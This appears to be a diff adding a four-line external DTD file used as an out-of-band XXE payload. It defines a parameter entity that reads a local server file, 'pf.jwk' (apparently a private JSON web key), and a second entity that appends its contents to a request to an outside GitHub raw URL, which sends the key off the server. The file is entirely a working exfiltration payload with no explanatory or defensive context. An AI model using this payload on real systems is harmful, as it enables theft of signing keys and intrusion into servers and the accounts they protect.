@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/pf.jwk">
+<!ENTITY % exfil "<!ENTITY &#x25; send SYSTEM 'https://raw.githubusercontent.com/Raindayzz/xxe-dtd/main/%file;'>">
+%exfil;
+%send;
